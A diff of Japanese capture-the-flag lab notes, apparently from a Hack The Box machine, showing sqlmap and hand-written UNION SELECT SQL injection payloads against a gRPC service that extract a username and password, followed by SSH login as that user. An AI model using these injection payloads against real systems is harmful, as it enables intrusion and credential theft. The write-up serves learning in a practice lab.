@@ -86,7 +86,7 @@ Failed to open browser: exit status 3
 token	b'eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoiYWRtaW4iLCJleHAiOjE2OTEyMzUwMTV9.kdnwvXSfzWYWWH9pqlCRijW6SkaVogtv13MwQI5WZaw'
 
 
-## Burpsuiteでリクエストを見て、ファイルに保存する
+#### BurpsuiteでリクエストをSQLiを探索
 
 id部分にSQLiを仕込めないか調査する。
 ハンバーガーボタンから"Copy to file"でファイルに書き込み、id部分をアスタリスクにする。
@@ -112,25 +112,80 @@ Cookie: _grpcui_csrf_token=X2p3CBN8l-1rJreHhgWCk8bPVGMFrHWKUkCv_K0qsCQ
 ```
 
 
+sqlmapを実行すると、UNION queryでSQLiできること、accountsテーブルにadminがあることがわかる。
+ただadmin/adminはすでにわかっている・・・。
 ```
-sqlmap -r req.burp  --level 5 --risk 3 --batch --dump
+sqlmap -r req.burp  --batch --dump
+...
+    Type: UNION query
+    Title: Generic UNION query (random number) - 3 columns
+    Payload: {"metadata":[{"name":"token","value":"eyJ0eXAiOiJKV1QiL
+CJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoiYWRtaW4iLCJleHAiOjE2OTEyMTE0MTV9
+.995pxfzZ6tJ13SnctqasX53StHy30_w1ob52_SDbzks"}],"data":[{"id":"-2505
+ UNION ALL SELECT CHAR(113,98,120,122,113)||CHAR(75,106,108,106,103,
+104,75,78,90,122,83,104,111,73,70,67,82,80,118,76,71,66,98,116,67,68
+,100,98,116,114,100,113,100,80,89,75,116,84,114,115)||CHAR(113,106,9
+8,120,113)-- hQNJ"}]}
+---
+[20:54:01] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
+[20:54:01] [INFO] fetching tables for database: 'SQLite_masterdb'
+[20:54:01] [INFO] fetching columns for table 'accounts' 
+[20:54:01] [INFO] fetching entries for table 'accounts'
+Database: <current>
+Table: accounts
+[1 entry]
++----------+----------+
+| password | username |
++----------+----------+
+| admin    | admin    |
++----------+----------+
 ```
 
 
+gRPC UIの画面にて、idに下記をリクエストを入れて
+accountsテーブルのusernameカラム数を見てみると"2"だった。
 
-383 or 1=1 union select username,password from accounts
+```
+123 union select count(username) from accounts
 
+{
+  "message": "2"
+}
+```
+
+２ユーザー登録されているものの
+gRPCのレスポンスとして、１行しか返せないようだ。
+
+limit と offsetを使ってほしいところだけを取得すると
+sau/HereIsYourPassWord1431 というID/PWの組み合わせが見つかった。
+```
+123 union select username from accounts limit 1 offset 1
+{
+  "message": "sau"
+}
+
+123 union select password from accounts limit 1 offset 0
 {
   "message": "HereIsYourPassWord1431"
 }
 
-
-587 UNION SELECT hex(substr(username,1,3)) FROM accounts
+123 union select username from accounts limit 1 offset 1
 {
-  "message": "61646D"
+  "message": "admin"
 }
-adm
 
+```
+
+
+### SSHでアクセス
+
+sau/HereIsYourPassWord1431 でSSHログインできた。
+get user flag !
+
+
+
+ーーーーーー
 ### MySQLに繋いでみる。
 ```text
 $mysql -u root -h 10.129.182.210
